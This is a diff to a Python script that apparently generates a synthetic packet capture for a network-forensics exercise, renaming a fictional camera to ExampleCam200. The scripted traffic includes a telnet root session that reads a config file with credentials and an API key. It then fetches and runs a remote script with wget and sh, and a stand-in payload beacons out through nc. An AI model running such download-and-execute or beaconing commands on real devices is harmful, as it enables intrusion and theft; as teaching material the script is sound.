@@ -1,6 +1,6 @@
 """
 Build ../bench3-mirror.pcapng: about 100 seconds of the bench 3 network,
-seen from a mirrored switch port, while a (made-up) BenchCam BC-200 boots
+seen from a mirrored switch port, while a (made-up) ExampleCam200 boots
 and runs. Everything is generated here except the HTTPS session, which is
 a real TLS 1.3 exchange recorded by capture_tls.py (its keys are kept in
 source/ for instructors and are not in the capture).
@@ -48,7 +48,7 @@ GW = ("192.168.50.1", "02:00:5e:10:00:01")        # router, DHCP, DNS, NTP
 LAPTOP = ("192.168.50.5", "8c:16:45:57:a3:e1")
 PI = ("192.168.50.77", "dc:a6:32:4e:91:0c")       # the unknown device
 CLOUD, BROKER, OUTSIDE = "203.0.113.50", "203.0.113.51", "198.51.100.9"
-SERIAL = "BC2-78578"
+SERIAL = "EC2-78578"
 
 PKTS = []  # (time offset in seconds, bytes)
 
@@ -121,7 +121,7 @@ class Conn:
 def dhcp(t):
     xid = 0x5A3C9177
     cm = bytes.fromhex(CAM[1].replace(":", ""))
-    common = [("client_id", b"\x01" + cm), ("hostname", b"bc200"), ("vendor_class_id", b"benchcam-bc200"),
+    common = [("client_id", b"\x01" + cm), ("hostname", b"ec200"), ("vendor_class_id", b"examplecam200"),
               ("param_req_list", [1, 3, 6, 12, 15, 28, 42])]
     srv = [("server_id", GW[0]), ("lease_time", 86400), ("subnet_mask", "255.255.255.0"), ("router", GW[0]),
            ("name_server", GW[0]), ("domain", b"lab.internal"), ("NTP_server", GW[0])]
@@ -159,7 +159,7 @@ def dns(t, name, answer):
 def ssdp(t):
     msg = ("NOTIFY * HTTP/1.1\r\nHOST: 239.255.255.250:1900\r\nCACHE-CONTROL: max-age=1800\r\n"
            f"LOCATION: http://{CAM[0]}:80/description.xml\r\nNT: upnp:rootdevice\r\nNTS: ssdp:alive\r\n"
-           "SERVER: Linux/4.19 UPnP/1.0 BenchCam-BC200/1.4.2\r\n"
+           "SERVER: Linux/4.19 UPnP/1.0 ExampleCam200/1.4.2\r\n"
            "USN: uuid:5a3c9177-bc20-4417-8000-02005e100417::upnp:rootdevice\r\n\r\n").encode()
     emit(t, Ether(src=CAM[1], dst="01:00:5e:7f:ff:fa") / IP(src=CAM[0], dst="239.255.255.250", ttl=4) /
          UDP(sport=1900, dport=1900) / Raw(msg))
@@ -221,14 +221,14 @@ def snapshot_jpeg():
         d.rectangle([x, 250 - h, x + w, 250], fill=c)              # equipment
     d.rectangle([250, 160, 300, 175], fill=(200, 60, 40))           # a board
     d.rectangle([0, 0, 640, 22], fill=(0, 0, 0))
-    d.text((8, 5), f"BENCH 3   BC-200 {SERIAL}   2025-11-20 14:20:18", fill=(255, 255, 255))
+    d.text((8, 5), f"BENCH 3   ExampleCam200 {SERIAL}   2025-11-20 14:20:18", fill=(255, 255, 255))
     buf = io.BytesIO()
     im.save(buf, "JPEG", quality=70)
     return buf.getvalue()
 
 
-LOGIN_PAGE = (b"<!doctype html>\n<html><head><title>BenchCam BC-200</title></head>\n"
-              b"<body><h1>BenchCam BC-200</h1><p>Firmware 1.4.2</p>\n"
+LOGIN_PAGE = (b"<!doctype html>\n<html><head><title>ExampleCam200</title></head>\n"
+              b"<body><h1>ExampleCam200</h1><p>Firmware 1.4.2</p>\n"
               b"<form action=\"/cgi-bin/login.cgi\" method=\"post\">\n"
               b"<input name=\"user\"> <input name=\"pass\" type=\"password\"> <button>Log in</button>\n"
               b"</form></body></html>\n")
@@ -246,7 +246,7 @@ def web_ui(t):
     ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:132.0) Gecko/20100101 Firefox/132.0"
     t = c.send(t, "c", f"GET / HTTP/1.1\r\nHost: {CAM[0]}\r\nUser-Agent: {ua}\r\nAccept: text/html\r\n\r\n".encode())
     t = c.send(t + 0.004, "s", http_response("200 OK", [("Server", "httpd"), ("Content-Type", "text/html")], LOGIN_PAGE))
-    form = b"user=admin&pass=benchcam123"
+    form = b"user=admin&pass=examplecam123"
     t = c.send(t + 2.83, "c", (f"POST /cgi-bin/login.cgi HTTP/1.1\r\nHost: {CAM[0]}\r\nUser-Agent: {ua}\r\n"
                               f"Content-Type: application/x-www-form-urlencoded\r\nContent-Length: {len(form)}\r\n"
                               f"Origin: http://{CAM[0]}\r\nReferer: http://{CAM[0]}/\r\n\r\n").encode() + form)
@@ -261,9 +261,9 @@ def web_ui(t):
 
 def rtsp(t):
     url = f"rtsp://{CAM[0]}:8554/stream1"
-    auth = "Authorization: Basic YWRtaW46YmVuY2hjYW0xMjM=\r\n"   # admin:benchcam123
+    auth = "Authorization: Basic YWRtaW46YmVuY2hjYW0xMjM=\r\n"   # admin:examplecam123
     ua = "User-Agent: LibVLC/3.0.21 (LIVE555 Streaming Media v2016.11.28)\r\n"
-    sdp = ("v=0\r\no=- 1700000000 1 IN IP4 192.168.50.23\r\ns=BC-200 live\r\nt=0 0\r\n"
+    sdp = ("v=0\r\no=- 1700000000 1 IN IP4 192.168.50.23\r\ns=ExampleCam200 live\r\nt=0 0\r\n"
            "m=video 0 RTP/AVP 96\r\na=rtpmap:96 H264/90000\r\na=control:trackID=0\r\n").encode()
     c = Conn(LAPTOP[0], 52130, CAM[0], 8554, rtt=0.0005)
     t = c.open(t)
@@ -277,7 +277,7 @@ def rtsp(t):
     t = req(t, f"OPTIONS {url} RTSP/1.0\r\nCSeq: 2\r\n{ua}\r\n")
     t = resp(t, "RTSP/1.0 200 OK\r\nCSeq: 2\r\nPublic: OPTIONS, DESCRIBE, SETUP, TEARDOWN, PLAY\r\n\r\n")
     t = req(t, f"DESCRIBE {url} RTSP/1.0\r\nCSeq: 3\r\n{ua}Accept: application/sdp\r\n\r\n")
-    t = resp(t, "RTSP/1.0 401 Unauthorized\r\nCSeq: 3\r\nWWW-Authenticate: Basic realm=\"BC-200\"\r\n\r\n")
+    t = resp(t, "RTSP/1.0 401 Unauthorized\r\nCSeq: 3\r\nWWW-Authenticate: Basic realm=\"ExampleCam200\"\r\n\r\n")
     t = req(t, f"DESCRIBE {url} RTSP/1.0\r\nCSeq: 4\r\n{auth}{ua}Accept: application/sdp\r\n\r\n")
     t = resp(t, f"RTSP/1.0 200 OK\r\nCSeq: 4\r\nContent-Base: {url}/\r\nContent-Type: application/sdp\r\n"
                 f"Content-Length: {len(sdp)}\r\n\r\n", sdp)
@@ -304,18 +304,18 @@ def rtsp(t):
 
 # --- the telnet session and what follows ---------------------------------------------------
 
-DEVICE_CONF = ("# BenchCam device settings\nmodel=BC-200\nadmin_user=admin\nadmin_pass=benchcam123\n"
-               "cloud_url=https://cloud.benchcam.example/api/v1\ncloud_api_key=BCK-EXAMPLE-4f2a9c7e1d8b6035\n"
+DEVICE_CONF = ("# ExampleCam device settings\nmodel=ExampleCam200\nadmin_user=admin\nadmin_pass=examplecam123\n"
+               "cloud_url=https://cloud.examplecam.example/api/v1\ncloud_api_key=ECK-EXAMPLE-4f2a9c7e1d8b6035\n"
                "stream_port=8554\n")
 
 STAND_IN = (
     "#!/bin/sh\n"
-    "# TRAINING STAND-IN (reverse_engineering_notes, benchcam-network-triage).\n"
+    "# TRAINING STAND-IN (reverse_engineering_notes, examplecam-network-triage).\n"
     "# A real attacker's script would go here. This one only leaves a marker\n"
     "# and starts the heartbeat you can see in the capture.\n"
     "echo \"$(date) u.sh ran\" > /tmp/.u_marker\n"
     "while true; do\n"
-    "  echo \"BC2-78578 $(cat /usr/share/benchcam/VERSION) up\" | nc 198.51.100.9 4444\n"
+    "  echo \"EC2-78578 $(cat /usr/share/examplecam/VERSION) up\" | nc 198.51.100.9 4444\n"
     "  sleep 10\n"
     "done\n"
 )
@@ -330,8 +330,8 @@ def telnet(t):
     t = c.send(t + 0.004, "s", b"\r\n\r\nBusyBox v1.33.1 (2025-10-14 09:12:44 UTC) built-in shell (ash)\r\n\r\n/ # ")
     session = [
         (3.1, "id", "uid=0(root) gid=0(root)"),
-        (2.4, "uname -a", "Linux bc200 4.19.232-benchcam #1 PREEMPT Tue Oct 14 09:12:44 UTC 2025 armv7l GNU/Linux"),
-        (4.0, "cat /etc/benchcam/device.conf", DEVICE_CONF.rstrip("\n").replace("\n", "\r\n")),
+        (2.4, "uname -a", "Linux ec200 4.19.232-examplecam #1 PREEMPT Tue Oct 14 09:12:44 UTC 2025 armv7l GNU/Linux"),
+        (4.0, "cat /etc/examplecam/device.conf", DEVICE_CONF.rstrip("\n").replace("\n", "\r\n")),
         (6.2, "wget -q -O /tmp/.u http://198.51.100.9/u.sh", None),
         (2.9, "sh /tmp/.u &", "[1] 412"),
         (1.7, "exit", None),
@@ -395,19 +395,19 @@ def main():
     emit(0.902, Ether(src=CAM[1], dst=GW[1]) / IP(src=CAM[0], dst=GW[0]) / UDP(sport=sport, dport=123) / Raw(req))
     emit(0.9031, Ether(src=GW[1], dst=CAM[1]) / IP(src=GW[0], dst=CAM[0]) / UDP(sport=123, dport=sport) / Raw(resp))
 
-    dns(1.214, "cloud.benchcam.example", CLOUD)
+    dns(1.214, "cloud.examplecam.example", CLOUD)
     tls_session(1.262)
 
-    dns(2.031, "mqtt.benchcam.example", BROKER)
+    dns(2.031, "mqtt.examplecam.example", BROKER)
     m = Conn(CAM[0], 48871, BROKER, 1883, rtt=0.058, ttl_server=52)
     t = m.open(2.049)
     connect = mqtt_pkt(0x10, mqtt_str("MQTT") + bytes([4, 0xC2]) + (30).to_bytes(2, "big") +
-                       mqtt_str(SERIAL) + mqtt_str("bc200") + mqtt_str("benchcam123"))
+                       mqtt_str(SERIAL) + mqtt_str("ec200") + mqtt_str("examplecam123"))
     t = m.send(t, "c", connect)
     t = m.send(t + 0.002, "s", mqtt_pkt(0x20, b"\x00\x00"))
-    t = m.send(t, "c", mqtt_pkt(0x82, (1).to_bytes(2, "big") + mqtt_str(f"benchcam/{SERIAL}/cmd") + b"\x01"))
+    t = m.send(t, "c", mqtt_pkt(0x82, (1).to_bytes(2, "big") + mqtt_str(f"examplecam/{SERIAL}/cmd") + b"\x01"))
     t = m.send(t + 0.002, "s", mqtt_pkt(0x90, (1).to_bytes(2, "big") + b"\x01"))
-    t = m.send(t, "c", publish(f"benchcam/{SERIAL}/status", "online", retain=True))
+    t = m.send(t, "c", publish(f"examplecam/{SERIAL}/status", "online", retain=True))
 
     ssdp(3.118)
     ssdp(3.219)
@@ -422,9 +422,9 @@ def main():
         temp += rng.uniform(-0.2, 0.3)
         payload = json.dumps({"uptime": uptime, "temp_c": round(temp, 1), "stream": tt > 20.05 and tt < 26,
                               "fw": "1.4.2", "rssi": rng.randint(-58, -51)}, separators=(",", ":"))
-        m.send(tt, "c", publish(f"benchcam/{SERIAL}/telemetry", payload))
+        m.send(tt, "c", publish(f"examplecam/{SERIAL}/telemetry", payload))
         if 31 < tt + 10 and tt < 31:
-            m.send(31.27, "s", publish(f"benchcam/{SERIAL}/cmd", json.dumps({"cmd": "set_interval", "value": 10})))
+            m.send(31.27, "s", publish(f"examplecam/{SERIAL}/cmd", json.dumps({"cmd": "set_interval", "value": 10})))
         tt += 10.0 + rng.uniform(-0.01, 0.01)
         uptime += 10
 
@@ -440,7 +440,7 @@ def main():
         frames.append(f)
     wrpcap(raw_out, frames)
     subprocess.run(["editcap", "-F", "pcapng", "--capture-comment",
-                    "Bench 3 switch, mirror of all ports, during a BC-200 reboot (ticket #4471 follow-up). -jlee",
+                    "Bench 3 switch, mirror of all ports, during an ExampleCam200 reboot (ticket #4471 follow-up). -jlee",
                     raw_out, OUT], check=True)
     os.remove(raw_out)
     print(f"Wrote {os.path.normpath(OUT)}: {len(PKTS)} packets, {PKTS[-1][0]:.1f} s")
